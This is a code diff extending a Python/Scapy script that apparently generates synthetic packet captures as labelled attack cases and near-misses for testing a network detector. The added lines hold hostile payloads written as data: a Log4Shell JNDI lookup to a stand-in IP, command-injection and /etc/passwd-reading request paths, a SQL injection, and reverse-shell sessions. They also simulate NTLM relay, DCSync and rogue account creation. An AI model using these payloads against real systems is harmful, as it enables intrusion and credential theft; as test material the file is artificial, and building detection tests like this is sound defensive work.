@@ -131,9 +131,9 @@ nt=lambda u:(lambda n:b'NTLMSSP\0\3\0\0\0'+struct.pack('<HHI',24,24,88+len(n))+s
 setup=lambda fl,u='ana':[(0,sm(1,0,b'\x19\0\0\1'+b'\0'*8+L2(88)+L2(len(nt(u)))+b'\0'*8+nt(u))),(1,sm(1,1,L2(9)+L2(fl)+L2(72)+L2(0)))]
 conv(1,445,nego(3)+setup(1)); case('smb-guest'); conv(1,445,nego(3)+setup(0)); near('smb-guest+smb-nosign+smb1--signed-login'); conv(1,445,nego(1)+setup(0)); case('smb-nosign')
 def g2b(g): a=g.split('-'); return L4(int(a[0],16))+L2(int(a[1],16))+L2(int(a[2],16))+bytes.fromhex(a[3]+a[4])
-UUID=dict(drsuapi='e3514235-4b06-11d1-ab04-00c04fc2dcd2',wmi='9556dc99-828c-11cf-a37e-00aa003240c7',svcctl='367abb81-9844-35f1-ad32-98f038001003',task='86d35949-83c9-4044-b424-db363231fd0c',efs='c681d488-d850-11d0-8c52-00c04fd90f7e',spool='12345678-1234-abcd-ef00-0123456789ab',nlog='12345678-1234-abcd-ef00-01234567cffb')
+UUID=dict(winreg='338cd001-2244-31f1-aaaa-900038001003',samr='12345778-1234-abcd-ef00-0123456789ac',drsuapi='e3514235-4b06-11d1-ab04-00c04fc2dcd2',wmi='9556dc99-828c-11cf-a37e-00aa003240c7',svcctl='367abb81-9844-35f1-ad32-98f038001003',task='86d35949-83c9-4044-b424-db363231fd0c',efs='c681d488-d850-11d0-8c52-00c04fd90f7e',spool='12345678-1234-abcd-ef00-0123456789ab',nlog='12345678-1234-abcd-ef00-01234567cffb')
 def pdu(t,body,cid): return bytes([5,0,t,3,16,0,0,0])+L2(16+len(body))+L2(0)+L4(cid)+body
-def dcom(t,i,ops,c=C,s=S,port=49667): conv(t,port,[(0,pdu(11,L2(4280)*2+L4(0)+b'\1\0\0\0'+L2(0)+b'\1\0'+g2b(UUID[i])+L4(dict(drsuapi=4,svcctl=2,wmi=0).get(i,1))+g2b('8a885d04-1ceb-11c9-9fe8-08002b104860')+L4(2),1)),(1,pdu(12,L2(4280)*2+L4(1)+L2(4)+b'135\0'+b'\0\0'+b'\1\0\0\0'+b'\0\0\0\0'+g2b('8a885d04-1ceb-11c9-9fe8-08002b104860')+L4(2),1))]+[m for k,o in enumerate(ops) for m in((0,pdu(0,L4(40)+L2(0)+L2(o)+b'\0'*40,2+k)),(1,pdu(2,L4(8)+L2(0)+b'\0\0'+b'\0'*8,2+k)))],c,s)
+def dcom(t,i,ops,c=C,s=S,port=49667): conv(t,port,[(0,pdu(11,L2(4280)*2+L4(0)+b'\1\0\0\0'+L2(0)+b'\1\0'+g2b(UUID[i])+L4(dict(drsuapi=4,svcctl=2,wmi=0).get(i,1))+g2b('8a885d04-1ceb-11c9-9fe8-08002b104860')+L4(2),1)),(1,pdu(12,L2(4280)*2+L4(1)+L2(4)+b'135\0'+b'\0\0'+b'\1\0\0\0'+b'\0\0\0\0'+g2b('8a885d04-1ceb-11c9-9fe8-08002b104860')+L4(2),1))]+[m for k,o in enumerate(ops) for m in((0,pdu(0,L4(40)+L2(0)+L2(o if isinstance(o,int) else o[0])+(b'\0'*40 if isinstance(o,int) else o[1]),2+k)),(1,pdu(2,L4(8)+L2(0)+b'\0\0'+b'\0'*8,2+k)))],c,s)
 def kdc(s,c='192.168.10.44'): udp(.5,c,s,50001,88,b'\x6a\x3a'+b'\0'*58); udp(.51,s,c,88,50001,b'\x6b\x3a'+b'\0'*58)
 DC2='10.20.0.11'
 kdc(S); dcom(1,'drsuapi',[0,3]); case('ad-dcsync'); kdc(S); kdc(DC2); dcom(1,'drsuapi',[0,3],DC2); dcom(2,'drsuapi',[0,12,1]); near('ad-dcsync--between-controllers-and-a-name-lookup')
@@ -255,3 +255,49 @@ conv(1,4840,hi+[(0,opn(b'Basic256Sha256')),(1,ua(b'ERRF',L4(0x80130000)+s_(b'not
 def pni(t,m,name,to=PC,vlan0=0): b=b'\5\1'+P4(9)+P2(0)+(lambda x:P2(len(x))+x)((lambda n:b'\2\2'+P2(2+len(n))+b'\0\0'+n+(b'\0' if len(n)%2 else b''))(name)+b'\1\2'+P2(14)+b'\0\1'+ipb('192.168.10.70')+b'\xff\xff\xff\0'+ipb('192.168.10.1')); put(t,Ether(src=m,dst=to,type=0x8892)/Raw(P2(0xfeff)+b+b'\0'*20))
 pni(1,'00:1b:1b:00:00:01',b'conveyor-1'); pni(1.1,'00:1b:1b:00:00:02',b'conveyor-1'); case('pn-name'); pni(1,'00:1b:1b:00:00:01',b'conveyor-1'); pni(1.1,'00:1b:1b:00:00:02',b'conveyor-2'); pni(3,'00:1b:1b:00:00:01',b'conveyor-1'); near('pn-name--two-names')
 io=lambda st:[put(1+k*.01,Ether(src='00:1b:1b:00:00:01',dst='00:1b:1b:00:00:09',type=0x8892)/Raw(P2(0x8001)+b'\x80'*40+P2(k*32)+bytes([st,0]))) for k in range(20)]; io(0x25); case('pn-stop'); io(0x35); near('pn-stop--running')
+
+# ---- servers of Windows and Linux ----
+LOG4='${jndi:ldap://198.51.100.77:1389/a}'; idc=b'uid=33(www-data) gid=33(www-data) groups=33(www-data)\n'; UB='archive.ubuntu.com'
+def lost(t,c,s,port,n=3): f=Tcp(t,c,s,port); [f.raw(0,'S',t=t+k*(k+1)/2) for k in range(n)]
+web(1,'/login',c=E2,ua=LOG4); conv(1.3,1389,[(0,b'\x30\x0c\2\1\1\x60\7\2\1\3\4\0\x80\0'),(1,b'\x30\x0c\2\1\1\x61\7\x0a\1\0\4\0\4\0')],c=S,s=E1); case('web-hit')
+web(1,'/ping?h=1;id',c=E2,body=idc); case('web-hit--output'); web(1,'/cgi-bin/x?c=;cat+/etc/passwd',c=E2); conv(2,4444,[(1,b'\0\1\2\3'*20)],c=S,s=E2); case('web-hit--calls-the-attacker')
+[web(1+k*20,'/health',body=b'up') for k in range(4)]; web(70,'/p?id=1+union+select+1',c=E2); conv(73,443,[(0,pad(300)),(1,pad(900))],c=S,s=E3); case('web-hit--calls-a-stranger',fin=90)
+[conv(1+k*20,443,[(0,pad(300)),(1,pad(900))],c=S,s=E3) for k in range(5)]; web(70,'/login',403,c=E2,ua=LOG4); near('web-hit--refused-and-the-usual-calls',fin=100)
+web(1,'/docs/id.html',body=b'<html><body><h1>The id command</h1>'+b'It prints text. '*30+b'uid=1000(ana) gid=1000(ana)</body></html>'); near('web-hit+rev-shell--manual-page')
+sh=lambda t,out,c=S,s=E1,port=4444:conv(t,port,out,c,s,0)
+sh(1,[(1,b'id\n'),(0,b'uid=0(root) gid=0(root) groups=0(root)\n')]); case('rev-shell'); sh(1,[(0,b'Microsoft Windows [Version 10.0.20348.2227]\r\n(c) Microsoft Corporation. All rights reserved.\r\n\r\nC:\\Windows\\system32>'),(1,b'whoami\r\n'),(0,b'whoami\r\nnt authority\\system\r\n\r\nC:\\Windows\\system32>')],port=443); case('rev-shell--windows')
+sh(1,[(0,b'www-data@web1:/var/www$ '),(1,b'ls\n'),(0,b'ls\r\nindex.php\r\nwww-data@web1:/var/www$ ')]); case('rev-shell--prompt'); sh(1,[(1,b'i'),(1,b'd'),(1,b'\n')]+[(0,bytes([x])) for x in b'uid=0(root) gid=0(root)\n']); case('rev-shell--letter-by-letter')
+conv(1,4444,[(0,b'id\n'),(1,b'uid=0(root) gid=0(root) groups=0(root)\n')]); case('rev-shell--open-port')
+conv(1,23,[(1,b'\r\nana@host1:~$ '),(0,b'ls\r\n'),(1,b'ls\r\na\r\nana@host1:~$ '),(0,b'id\r\n'),(1,b'uid=0(root) gid=0(root)\r\nana@host1:~$ ')]); near('rev-shell--telnet'); conv(1,4000,[(0,b'STATUS a@b\n'),(1,b'OK price > 10\nuser@host 5\n'),(0,b'NEXT\n'),(1,b'OK 20$\n')]); near('rev-shell--text-protocol')
+tryp=lambda t,port,c=C,s=S:conv(t,port,[(1,rnd(40)),(0,rnd(120)),(1,rnd(120)),(0,rnd(60)),(1,rnd(40))],c,s)
+def stay(t,port,c=C,s=S): f=conv(t,port,[(1,rnd(40)),(0,rnd(900)),(1,rnd(900))],c,s,0); [(setattr(f,'t',t+k*3),f.send(1,rnd(1200)),setattr(f,'t',f.t+.01),f.ackit(0)) for k in range(1,16)]; f.close()
+[tryp(1+k*2,22) for k in range(12)]; stay(30,22); case('login-won',fin=90); [tryp(1+k*2,3389,E2) for k in range(14)]; stay(33,3389,E2); case('login-won--rdp',fin=90)
+[conv(1+k*.5,445,nego(3)+[(0,setup(0)[0][1]),(1,sm(1,1,b'\x09\0\0\0\0\0\0\0',0xc000006d))]) for k in range(12)]; conv(9,445,nego(3)+setup(0)); case('login-won--smb')
+[tryp(1+k*2,22) for k in range(3)]; stay(10,22); near('login-won--three-mistakes',fin=70); [tryp(1+k*2,22) for k in range(20)]; near('login-won--many-short-jobs',fin=60); [tryp(1+k*2,22) for k in range(12)]; stay(30,22,c='192.168.10.50'); near('login-won--session-of-another-host',fin=90)
+ch=lambda n:b'NTLMSSP\0\2\0\0\0'+L2(0)*2+L4(56)+b'\5\2\x89\xa2'+n+b'\0'*8+L2(0)*2+L4(56)+b'\x0a\0\x7c\x4f\0\0\0\x0f'; chs=lambda n:[(0,sm(1,0,b'\x19\0\0\1'+b'\0'*8+L2(88)+L2(40)+b'\0'*8+b'NTLMSSP\0\1\0\0\0'+b'\0'*28)),(1,sm(1,1,L2(9)+L2(0)+L2(72)+L2(len(ch(n)))+ch(n),0xc0000016))]
+import base64; hch=lambda n:rr('/certsrv/',401,'WWW-Authenticate: NTLM %s\r\n'%base64.b64encode(ch(n)).decode()); N8,M8=bytes(range(17,25)),bytes(range(33,41)); MID='192.168.10.66'
+conv(1,445,nego(1)+chs(N8),c=MID,s=S); conv(1.1,445,nego(1)+chs(N8),c=C,s=MID); case('ntlm-relay'); conv(1,80,hch(N8),c=MID,s=S); conv(1.1,445,nego(1)+chs(N8),c=C,s=MID); case('ntlm-relay--to-a-site')
+conv(1,445,nego(1)+chs(N8),c=MID,s=S); conv(1.1,445,nego(1)+chs(M8),c=C,s=MID); near('ntlm-relay--two-logins'); conv(1,80,hch(N8),c=MID,s=S); conv(1.1,80,hch(N8),c=C,s=MID); near('ntlm-relay--web-proxy'); conv(1,445,nego(3)+chs(N8),c=C,s=S); conv(1.0002,445,nego(3)+chs(N8),c='203.0.113.5',s=S); near('ntlm-relay--both-sides-of-the-nat')
+dcom(1,'winreg',[2,15,20,20]); case('reg-save'); dcom(1,'winreg',[2,15,31]); case('reg-save--ex'); dcom(1,'winreg',[2,15,17,17,5]); near('reg-save--only-reads')
+acc=lambda n:(lambda u:b'\0'*20+L2(len(u))+L2(len(u))+L4(0x20000)+L4(len(n))+L4(0)+L4(len(n))+u+b'\0'*8)(n.encode('utf-16le'))
+dcom(1,'samr',[64,5,(50,acc('support2')),58]); case('acct-new'); dcom(1,'samr',[64,5,31]); case('acct-new--group'); dcom(1,'samr',[64,5,(50,acc('PC-0042$')),58]); near('acct-new--computer-joins'); dcom(1,'samr',[64,5,17,34,36]); near('acct-new--only-reads')
+SRV='_ldap._tcp.dc._msdcs.corp.example.local'; srvr=DNSRRSRV(rrname=SRV,type='SRV',ttl=600,priority=0,weight=100,port=389,target='dc1.corp.example.local')
+[q(1+k*2,SRV,'SRV',rcode=3) for k in range(3)]; case('dc-none'); q(1,SRV,'SRV',an=srvr); q(1.1,'dc1.corp.example.local',an=rec('dc1.corp.example.local',DC2)); [lost(2+k*10,C,DC2,389) for k in range(2)]; case('dc-none--silent',fin=60)
+q(1,SRV.replace('_tcp.','_tcp.Branch._sites.'),'SRV',rcode=3); q(1.1,SRV,'SRV',an=srvr); near('dc-none--site-without-a-controller')
+hk=lambda ty,k:(lambda b:P4(len(b)+10)+b'\x08\x1f'+b+b'\0'*8)((lambda x:P4(len(x))+x)(P4(len(ty))+ty+P4(32)+k)+P4(32)+b'\x33'*32+P4(83)+b'\x44'*83)
+KX=['curve25519-sha256','ssh-ed25519']+['aes256-gcm@openssh.com']*2+['hmac-sha2-256']*2+['none']*2+['']*2; shk=lambda t,k,ty=b'ssh-ed25519':conv(t,22,[(1,b'SSH-2.0-OpenSSH_9.6\r\n'),(0,b'SSH-2.0-OpenSSH_9.9\r\n'),(0,kex(KX)),(1,kex(KX)),(0,P4(44)+b'\6\x1e'+P4(32)+b'\x22'*32+b'\0'*6),(1,hk(ty,bytes([k])*32)),(0,rnd(200)),(1,rnd(200))])
+shk(1,1); shk(5,1); shk(9,2); case('ssh-hostkey'); [shk(1+k*3,1+k%2) for k in range(6)]; case('ssh-hostkey--balancer'); shk(1,1); shk(5,1); shk(9,2,b'ssh-dss-old'); near('ssh-hostkey--two-kinds-of-key')
+RFB=b'RFB 003.008\n'; ini=b'\4\0\3\0'+b'\x20\x18\0\1\0\xff\0\xff\0\xff\x10\x08\0\0\0\0'+P4(4)+b'desk'
+conv(1,5900,[(1,RFB),(0,RFB),(1,b'\1\1'),(0,b'\1'),(1,b'\0\0\0\0'),(0,b'\1'),(1,ini)]); case('desk-open'); conv(1,5900,[(1,RFB),(0,RFB),(1,b'\1\2'),(0,b'\2'),(1,b'\x5c'*16),(0,b'\x6a'*16),(1,b'\0\0\0\0'),(0,b'\1'),(1,ini)]); near('desk-open--vnc-with-password')
+xs=lambda au:b'l\0'+L2(11)+L2(0)+L2(18 if au else 0)+L2(16 if au else 0)+b'\0\0'+(b'MIT-MAGIC-COOKIE-1\0\0'+b'\5'*16 if au else b''); xr=b'\1\0'+L2(11)+L2(0)+L2(8)+b'\0'*32
+conv(1,6000,[(0,xs(0)),(1,xr)]); case('desk-open--x11'); conv(1,6000,[(0,xs(1)),(1,xr)]); near('desk-open--x11-with-cookie'); conv(1,6000,[(0,xs(0)),(1,b'\0\x10'+L2(11)+L2(0)+L2(4)+b'No protocol spec')]); near('desk-open--x11-refused')
+rs=lambda ans,s=S:conv(1,873,[(1,b'@RSYNCD: 31.0\n'),(0,b'@RSYNCD: 31.0\n'),(0,b'backup\n'),(1,ans)],s=s)
+rs(b'@RSYNCD: OK\n'); case('desk-open--rsync'); rs(b'@RSYNCD: AUTHREQD abcdefgh\n'); near('desk-open--rsync-with-password'); rs(b'@RSYNCD: OK\n',E1); near('desk-open--public-mirror')
+[q(1+k*3,UB,rcode=3) for k in range(4)]; case('upd-fail'); q(1,UB,an=rec(UB,E1)); [lost(2+k*8,C,E1,80) for k in range(4)]; case('upd-fail--blocked',fin=60)
+q(1,UB,an=rec(UB,E1)); [web(2+k,'/ubuntu/dists/bionic/Release',404,host=UB,s=E1) for k in range(4)]; case('upd-fail--old-version'); [web(2+k*2,'/ClientWebService/client.asmx',503,me='POST',data=b'<a/>',port=8530) for k in range(4)]; case('upd-fail--wsus')
+q(1,UB,an=rec(UB,E1)); [lost(2+k*4,C,E1,80) for k in range(3)]; q(20,UB,an=rec(UB,E3)); web(21,'/ubuntu/dists/noble/InRelease',host=UB,s=E3); near('upd-fail--another-mirror-worked',fin=60); q(1,UB,an=rec(UB,E1)); web(2,'/ubuntu/a',404,host=UB,s=E1); web(3,'/ubuntu/b',host=UB,s=E1); near('upd-fail--one-missing-file')
+from scapy.all import ICMP
+def ping(t,b,i,ans=0,a=C): put(t,ip(a,b)/ICMP(type=8,id=i,seq=1)/Raw(b'a'*32)); ans and put(t+.002,ip(b,a)/ICMP(type=0,id=i,seq=1)/Raw(b'a'*32))
+[ping(1+k*.05,'10.20.3.%d'%(1+k),k,k%9==0) for k in range(60)]; case('scan-host--ping'); [ping(1+k*.2+r*6,'10.20.3.%d'%(1+k),k+r*50) for r in range(8) for k in range(20)]; near('scan-host--monitor-of-hosts-that-are-off')
+conv(1,80,rr('/ads/client31.dll?GetSAd=1',body=b'<html><script src="/a.js"></script></html>',host='ads.example.com'),s=E1); conv(2,80,rr('/beacon.dll?c=2',body=b'GIF89a\1\0\1\0\0\0\0;',host='ads.example.com'),s=E1); near('exe-http--page-made-by-a-dll')
+conv(1,80,rr('/x/up.dll',body=b'\x9a\x4f\1\x88'+pad(400),host='files.example.net'),s=E1); case('exe-http--scrambled')
